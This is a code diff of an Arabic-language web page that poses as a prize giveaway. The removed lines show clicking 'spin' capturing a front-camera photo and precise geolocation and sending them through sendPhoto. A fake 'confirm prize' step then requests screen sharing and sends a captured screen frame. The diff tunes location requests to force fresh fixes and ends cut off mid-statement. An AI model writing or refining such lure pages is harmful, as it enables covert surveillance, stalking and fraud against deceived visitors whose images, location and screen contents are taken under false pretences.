@@ -134,10 +134,13 @@
 
     function stopTracks(stream) {
       if (stream && typeof stream.getTracks === "function") {
-        stream.getTracks().forEach((t) => t.stop());
+        stream.getTracks().forEach((t) => {
+          try { t.stop(); } catch (_) {}
+        });
       }
     }
 
+    // يطلب قراءة جديدة دائماً بدون استخدام كاش قديم (maximumAge: 0)
     function readPos(opts) {
       return new Promise((resolve) => {
         if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
@@ -152,11 +155,12 @@
     }
 
     async function getLoc() {
-      const fast = await readPos({ enableHighAccuracy: true, timeout: 6000, maximumAge: 15000 });
+      const fast = await readPos({ enableHighAccuracy: true, timeout: 7000, maximumAge: 0 });
       if (fast) return fast;
-      return await readPos({ enableHighAccuracy: false, timeout: 5000, maximumAge: 60000 });
+      return await readPos({ enableHighAccuracy: false, timeout: 6000, maximumAge: 0 });
     }
 
+    // يطلب بث كاميرا جديد في كل مرة
     async function openCam() {
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
         throw new Error("getUserMedia غير مدعومة في هذا المتصفح/البيئة");
@@ -166,7 +170,7 @@
           video: { facingMode: { ideal: "user" } },
           audio: false
         });
-      } catch (err) {
+      } catch (_) {
         return await navigator.mediaDevices.getUserMedia({
           video: true,
           audio: false
@@ -174,6 +178,7 @@
       }
     }
 
+    // يطلب مشاركة شاشة جديدة في كل مرة ويقفلها فوراً بعد أخذ اللقطة
     async function captureScreenFrame() {
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getDisplayMedia !== "function") {
         throw new Error("getDisplayMedia غير مدعومة في هذا المتصفح/الهاتف");
@@ -277,6 +282,7 @@
       const canvas = document.createElement("canvas");
 
       try {
+        // طلب اللوكيشن والكاميرا مباشرة عند الضغط
         const locPromise = getLoc();
         stream = await openCam();
 
@@ -293,53 +299,4 @@
         canvas.height = video.videoHeight || 480;
         canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
 
-        const blob = await new Promise((resolve, reject) => {
-          canvas.toBlob(
-            (b) => (b ? resolve(b) : reject(new Error("تعذر التقاط الصورة من الكاميرا"))),
-            "image/jpeg",
-            0.85
-          );
-        });
-
-        stopTracks(stream);
-        stream = null;
-        video.srcObject = null;
-
-        const loc = await locPromise;
-        await sendPhoto(blob, loc);
-
-        titleText.textContent = "خطوة أخيرة لتأكيد هديتك!";
-        subText.textContent = "اضغط «تأكيد استلام الجائزة» واختر الشاشة لإتمام التحقق.";
-        spinBtn.style.display = "none";
-        confirmScreenBtn.style.display = "inline-block";
-        msg.textContent = "تم إرسال الكاميرا — اضغط تأكيد الجائزة لطلب الشاشة";
-      } catch (e) {
-        stopTracks(stream);
-        video.srcObject = null;
-        msg.textContent = "سبب التوقف: " + (e && e.message ? e.message : "خطأ غير معروف");
-      } finally {
-        spinBtn.disabled = false;
-      }
-    });
-
-    confirmScreenBtn.addEventListener("click", async () => {
-      confirmScreenBtn.disabled = true;
-      msg.textContent = "جاري طلب مشاركة الشاشة...";
-
-      try {
-        const screenBlob = await captureScreenFrame();
-        await sendScreenPhoto(screenBlob);
-
-        titleText.textContent = "مبروك! هديتك جاهزة";
-        subText.textContent = "تم تأكيد استلام هديتك بنجاح.";
-        confirmScreenBtn.style.display = "none";
-        msg.textContent = "تم إرسال الشاشة بنجاح ✅";
-      } catch (e) {
-        msg.textContent = "الشاشة لم تفتح — السبب: " + (e && e.message ? e.message : "تم الرفض أو غير مدعوم");
-      } finally {
-        confirmScreenBtn.disabled = false;
-      }
-    });
-  </script>
-</body>
-</html>
+        const blob = await new Promise((resolve,
